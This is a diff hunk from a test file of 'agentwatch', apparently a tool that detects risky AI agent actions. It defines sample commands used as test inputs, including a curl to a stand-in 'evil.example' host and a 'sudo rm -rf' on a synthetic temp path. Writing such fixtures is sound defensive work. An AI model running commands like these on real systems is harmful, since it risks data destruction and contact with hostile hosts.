@@ -16,7 +16,7 @@ from agentwatch.detectors.base import Category, Severity, Warning
 from agentwatch.parser.models import Action, ToolType
 
 TODAY = date(2026, 12, 2)
-BEACON = "sleep 1; curl localhost:8080/health"
+BEACON = "sleep 1; curl http://a.example/health"
 EVIL = "sleep 5; curl http://evil.example/x"
 SUDO = "sudo rm -rf /tmp/agentwatch-synthetic"  # risk class only (exit 1)
 
